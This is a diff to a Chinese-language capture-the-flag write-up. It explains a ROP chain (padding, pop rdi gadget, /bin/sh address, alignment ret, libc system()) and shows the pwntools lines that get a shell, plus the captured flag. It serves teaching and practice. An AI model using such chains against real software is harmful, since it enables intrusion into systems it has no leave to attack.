@@ -170,12 +170,28 @@ void gift(){
 	
 	set_info(3, b'A'*0x8 + p64(pop_rdi) + p64(binsh) + p64(ret) + p64(libc_system))
    ```
-8. 結束並進入 shell
+
+   程式執行 ret 後：
+	1. 跳到 `pop rdi; ret`。
+	2. 上一條 `pop rdi` 將 `bin/sh` 放進 RDI（x86-64 的第一個函式參數）。
+	3. `ret` gadget 調整 Stack Alignment。
+	4. 跳到 `system()`，此時 RDI 指向 /bin/sh。
+   
+   ```
+	Payload	          大小      用途
+	-----------------------------------------------------------------
+	b'A'*0x8          8 bytes  Padding，saved RBP
+	p64(pop_rdi)      8 bytes  將下一個值放進 RDI
+	p64(binsh)        8 bytes  /bin/sh 字串的位址
+	p64(ret)          8 bytes  調整 Stack Alignment
+	p64(libc_system)  8 bytes  呼叫 system()
+   ```
+10. 結束並進入 shell
    ```python
    r.sendlineafter(b'>>> ', b'5')
 	r.interactive()
    ```
-9. 獲得 flag
+11. 獲得 flag
    ![[W9-5_flag.png|536]]
-10. flag = `CTF{Slimes_issss_so_cute_and_evil!!!So_crazy_you_really_love_SLIME!!!!!@~}`
+12. flag = `CTF{Slimes_issss_so_cute_and_evil!!!So_crazy_you_really_love_SLIME!!!!!@~}`
    
